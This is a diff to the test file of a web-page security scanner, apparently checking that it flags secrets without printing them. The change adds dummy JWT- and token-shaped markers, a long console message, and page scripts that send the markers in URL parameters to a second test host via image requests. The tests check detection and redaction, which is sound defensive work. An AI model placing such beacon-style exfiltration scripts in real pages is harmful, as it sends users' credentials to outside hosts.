@@ -46,8 +46,12 @@ const MARK = {
   urlParam: 'sjmarkerparam' + '0123456789',
   cookie: 'sjmarkercookie' + '0123456789',
   header: 'sjmarkerheader' + '0123456789',
+  // the console check cuts a message at 500 characters: this one starts short of the cut and ends past it
+  longJwt: ['eyJ' + 'sjmarkerlonghead', 'eyJ' + 'sjmarkerlongbody', 'sjmarkerlongsign'],
+  // one character written as %4D, after enough characters to match the shape on their own
+  partly: ['gh', `p_${'0'.repeat(36)}%4DARKERPART`],
 };
-const TAILS = ['SJMARKERHTML0001', 'SJMARKERSCRP0001', 'SJMARKERCONS0001', 'sjmarkerurl', 'sjmarkerenc', 'sjmarkerparam', 'sjmarkercookie', 'sjmarkerheader'];
+const TAILS = ['SJMARKERHTML0001', 'SJMARKERSCRP0001', 'SJMARKERCONS0001', 'sjmarkerurl', 'sjmarkerenc', 'sjmarkerparam', 'sjmarkercookie', 'sjmarkerheader', 'sjmarkerlong', 'ARKERPART'];
 const BINARY = /\.(png|jpe?g|webp|zip)$/;
 
 /** A list of parts as a script expression that joins them, so the page's HTML never holds the whole value. */
@@ -84,6 +88,8 @@ describe('the security check never prints a secret', () => {
       // a name that is in no credential list: only the shape of the value can mask it
       `new Image().src = '${other.url}/pixel.png?payload=' + ${joined(MARK.encodedJwt, '%2E')};`,
       `new Image().src = '${other.url}/pixel.png?api_key=' + ${joined(['sjmarker', 'param0123456789'])};`,
+      `console.error('x '.repeat(232) + ${joined(MARK.longJwt, '.')} + ' y'.repeat(100));`,
+      `new Image().src = '${other.url}/pixel.png?note=' + ${joined(MARK.partly)};`,
     ].join('\n');
     const body = page(`<p>${MARK.html}</p><script>${script}</script>`);
     site = await startServer({
@@ -106,6 +112,7 @@ describe('the security check never prints a secret', () => {
       'secret-in-page aws-access-key-id',
       `secret-in-url ${otherHost} api_key`,
       `secret-in-url ${otherHost} data`,
+      `secret-in-url ${otherHost} note`,
       `secret-in-url ${otherHost} payload`,
       'server-disclosure x-powered-by',
     ].sort();
@@ -120,6 +127,8 @@ describe('the security check never prints a secret', () => {
     expect(securityOf(report).find((f) => subjectOf(f) === 'aws-access-key-id')?.message).toBe('secret-in-page: the page HTML holds an AWS access key id AKIA…REDACTED');
     expect(report.findings.some((f: ReportFinding) => f.source === 'console' && f.message.includes('AKIA…REDACTED'))).toBe(true);
     expect(other.requests.some((q) => q.url.includes(MARK.encodedJwt.join('%2E')))).toBe(true);
+    expect(other.requests.some((q) => q.url.includes(MARK.partly.join('')))).toBe(true);
+    expect(report.findings.some((f: ReportFinding) => f.source === 'console' && f.message.endsWith('...'))).toBe(true); // the long line was cut
 
     const files = await textFiles(dir);
     expect(Object.keys(files)).toEqual(expect.arrayContaining(['report.json', 'report.html', 'summary.md', 'junit.xml']));
